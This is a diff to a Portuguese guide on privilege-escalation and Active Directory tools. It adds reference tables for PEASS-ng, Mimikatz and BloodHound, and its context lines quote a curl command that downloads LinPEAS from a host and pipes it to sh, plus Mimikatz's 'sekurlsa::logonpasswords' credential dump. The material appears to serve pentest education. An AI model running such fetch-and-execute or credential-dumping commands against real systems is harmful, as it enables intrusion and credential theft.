@@ -18,6 +18,15 @@ Uma vez estabelecido o acesso inicial, geralmente restrito a um usuário de baix
 
 **Para que serve:** Listar configurações inseguras que permitem elevar privilégios em Linux e Windows.
 
+| Ficha rápida | |
+| --- | --- |
+| Interface | Terminal |
+| Licença | Livre (GPL-2.0 ou posterior, com ressalvas do projeto) |
+| Sistemas | Linux, outros Unix, macOS e Windows |
+| No Kali | Já vem instalada (pacote `peass`) |
+| Site oficial | [github.com/peass-ng/PEASS-ng](https://github.com/peass-ng/PEASS-ng) |
+| Documentação | [README do projeto](https://github.com/peass-ng/PEASS-ng#readme) |
+
 ??? info "Como funciona"
 
     A PEAS Suite (*Privilege Escalation Awesome Scripts*) compreende dois *scripts* de enumeração massiva e automatizada — LinPEAS (Bash, para sistemas Unix-like) e WinPEAS (C#/.NET, para sistemas Windows) — projetados para varrer sistematicamente o sistema operacional comprometido em busca de vetores de escalonamento de privilégios.
@@ -63,6 +72,15 @@ curl -s http://10.0.5.100:8080/linpeas.sh | sh > resultado_linpeas.txt
 <span class="tool-tag">windows</span> <span class="tool-tag">senhas</span> <span class="tool-tag">active-directory</span> <span class="tool-tag">terminal</span>
 
 **Para que serve:** Demonstrar como credenciais ficam expostas na memória de sistemas Windows.
+
+| Ficha rápida | |
+| --- | --- |
+| Interface | Terminal |
+| Licença | Livre (CC BY 4.0) |
+| Sistemas | Windows |
+| No Kali | Já vem instalada (pacote `mimikatz`) |
+| Site oficial | [github.com/gentilkiwi/mimikatz](https://github.com/gentilkiwi/mimikatz) |
+| Documentação | [Wiki do projeto](https://github.com/gentilkiwi/mimikatz/wiki) |
 
 ??? info "Como funciona"
 
@@ -113,6 +131,15 @@ sekurlsa::logonpasswords
 <span class="tool-tag">active-directory</span> <span class="tool-tag">windows</span> <span class="tool-tag">interface-gráfica</span>
 
 **Para que serve:** Visualizar em grafos permissões e relações de risco no *Active Directory*.
+
+| Ficha rápida | |
+| --- | --- |
+| Interface | Web |
+| Licença | Livre (Apache-2.0) |
+| Sistemas | Linux, Windows e macOS (com Docker) |
+| No Kali | Instalação avulsa (pacote `bloodhound`) |
+| Site oficial | [github.com/SpecterOps/BloodHound](https://github.com/SpecterOps/BloodHound) |
+| Documentação | [bloodhound.specterops.io](https://bloodhound.specterops.io/home) |
 
 !!! info "Instalação avulsa: não vem por padrão no Kali"
 
